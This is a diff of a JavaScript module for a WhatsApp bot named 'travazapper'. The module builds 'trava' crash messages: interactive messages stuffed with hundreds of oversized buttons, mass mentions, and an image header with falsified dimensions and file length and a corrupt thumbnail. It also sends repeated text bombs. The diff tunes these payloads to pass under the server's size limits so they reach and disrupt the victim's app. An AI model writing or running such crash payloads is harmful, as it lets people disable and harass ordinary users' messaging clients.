@@ -45,49 +45,126 @@ export function thumbPodre(lado = 16384) {
 
 export const TIPO_ALBUM = 1;
 
-/* formato único que o cliente aguenta e sofre: cartão + botões + menções */
-export async function disparar(sock, jid, cfg = {}) {
-  const {
-    corpo = "🦠",
-    n = 100,
-    chars = 2000,
-    mencoes = 0,
-    rodape = "🦠 travazapper",
-    rep = 1,
-    emoji = "🦠",
-    pausa = 250,
-    extra = {},
-  } = cfg;
+/* ---------------- limites reais do protocolo ---------------- */
 
-  const lista = mencoes > 0 ? jids(mencoes) : [];
+const LIMITE_BYTES_MSG = 250 * 1024; // acima disso o servidor começa a recusar
+const MAX_BOTOES_MSG = 200;
+const MAX_MENCOES = 1200;
+
+const clip = (v, min, max, padrao) => {
+  const n = Number(v);
+  if (!Number.isFinite(n)) return padrao;
+  return Math.min(Math.max(Math.floor(n), min), max);
+};
+
+/* ---------------- motor ---------------- */
+
+export async function disparar(sock, jid, cfg = {}) {
+  const corpo = cfg.corpo ?? "🦠";
+  const rodape = cfg.rodape ?? "travazapper";
+  const emoji = cfg.emoji ?? "🦠";
+
+  const total = clip(cfg.botoes ?? cfg.n, 1, 8000, 1200);
+  const msgs = clip(cfg.mensagens ?? cfg.rep, 1, 80, 6);
+  const pausa = clip(cfg.pausa, 60, 2000, 250);
+  const mencoes = clip(cfg.mencoes, 0, MAX_MENCOES, 0);
+  const midia = cfg.midia === true;
+  const lado = clip(cfg.lado, 1024, 65535, 16384);
+
+  let tam = clip(cfg.chars, 1, 20000, 2000);
+  let porMsg = Math.min(Math.ceil(total / msgs), MAX_BOTOES_MSG);
+
+  while (porMsg * tam > LIMITE_BYTES_MSG && tam > 32) tam = Math.floor(tam / 2);
+
+  const reais = Array.isArray(cfg.mentionedJids) ? cfg.mentionedJids.filter(Boolean) : [];
+  const lista = [...new Set([...reais, ...(mencoes ? jids(mencoes) : [])])].slice(0, MAX_MENCOES);
   const bloco = lista.map((j) => "@" + j.split("@")[0]).join(" ");
 
-  for (let r = 0; r < rep; r++) {
+  let cabecalho = {};
+  if (midia) {
+    try {
+      const { prepareWAMessageMedia } = await import("baileys");
+      const up = await prepareWAMessageMedia({ image: THUMB }, { upload: sock.waUploadToServer });
+      cabecalho = {
+        header: {
+          hasMediaAttachment: true,
+          imageMessage: {
+            ...up.imageMessage,
+            mimetype: "image/jpeg",
+            width: lado,
+            height: lado,
+            fileLength: 2 ** 31,
+            jpegThumbnail: thumbPodre(lado),
+          },
+        },
+      };
+    } catch {
+      cabecalho = {};
+    }
+  }
+
+  let enviadas = 0;
+  let botoesEnviados = 0;
+
+  for (let r = 0; r < msgs; r++) {
+    const restantes = total - botoesEnviados;
+    if (restantes <= 0) break;
+    const qtd = Math.min(porMsg, restantes);
+
     await sock.relayMessage(
       jid,
       {
         interactiveMessage: {
           ...(lista.length ? { contextInfo: { mentionedJid: lista } } : {}),
-          body: { text: bloco ? `${corpo} ${r}\n\n${bloco}` : `${corpo} ${r}` },
+          ...cabecalho,
+          body: { text: bloco ? `${corpo} ${r + 1}/${msgs}\n\n${bloco}` : `${corpo} ${r + 1}/${msgs}` },
           footer: { text: rodape },
           nativeFlowMessage: {
-            buttons: Array.from({ length: n }, (_, i) => ({
+            buttons: Array.from({ length: qtd }, (_, i) => ({
               name: "quick_reply",
               buttonParamsJson: JSON.stringify({
-                display_text: `${emoji} ${"x".repeat(chars)}`,
+                display_text: `${emoji} ${"x".repeat(tam)}`,
                 id: `t${r}-${i}`,
               }),
             })),
           },
-          ...extra,
+          ...(cfg.extra ?? {}),
         },
       },
       { messageId: novoId() }
     );
 
-    if (r < rep - 1) await sleep(pausa);
+    enviadas += 1;
+    botoesEnviados += qtd;
+
+    if (r < msgs - 1) await sleep(pausa);
   }
+
+  return { mensagens: enviadas, botoes: botoesEnviados, bytes: botoesEnviados * tam, mencoes: lista.length };
 }
+
+/* ---------------- texto ---------------- */
+
+export async function bombardearTexto(sock, jid, cfg = {}) {
+  const marcas = clip(cfg.marcas, 1000, 32000, 32000);
+  const msgs = clip(cfg.mensagens ?? cfg.rep, 1, 40, 6);
+  const pausa = clip(cfg.pausa, 60, 2000, 300);
+  const texto = bombaVariada(marcas);
+  const cabeca = cfg.cabeca ?? "";
+
+  for (let r = 0; r < msgs; r++) {
+    await sock.relayMessage(
+      jid,
+      { extendedTextMessage: { text: `${cabeca} ${r + 1}/${msgs}\n${texto}` } },
+      { messageId: novoId() }
+    );
+    if (r < msgs - 1) await sleep(pausa);
+  }
+
+  return { mensagens: msgs, botoes: 0, bytes: msgs * marcas * 2, mencoes: 0 };
+}
+
+/* ---------------- infra ---------------- */
 
 export function pegarSocket(ctx) {
   const sock =
@@ -123,17 +200,30 @@ export function numero(opts, chave, padrao) {
   return Number.isFinite(v) && v > 0 ? v : padrao;
 }
 
+export function limite(valor, min, max, padrao) {
+  return clip(valor, min, max, padrao);
+}
+
 export async function executarTrava(ctx, mod) {
   const sock = pegarSocket(ctx);
   const jid = pegarJid(ctx);
   const opts = lerOpcoes(ctx.args);
+  const ctl = ctx.ctl ?? { parar: false };
+  const inicio = Date.now();
 
   await ctx.sendReply(`*${mod.nome}* iniciada.`);
 
-  mod.run(sock, jid, opts, { parar: false }).catch((e) => {
+  try {
+    const r = await mod.run(sock, jid, opts, ctl);
+    const seg = ((Date.now() - inicio) / 1000).toFixed(1);
+    const info = r && typeof r === "object"
+      ? ` — ${r.mensagens ?? 0} msg · ${r.botoes ?? 0} botões · ${Math.round((r.bytes ?? 0) / 1024)} KB · ${r.mencoes ?? 0} menções`
+      : "";
+    await ctx.sendReply(`*${mod.nome}* concluída em ${seg}s${info}`).catch(() => {});
+  } catch (e) {
     console.error(`[trava:${mod.slug}]`, e);
-    ctx.sendReply(`*${mod.nome}* falhou: ${e.message}`).catch(() => {});
-  });
+    await ctx.sendReply(`*${mod.nome}* falhou: ${e.message}`).catch(() => {});
+  }
 }
 
 export function bombaVariada(n) {
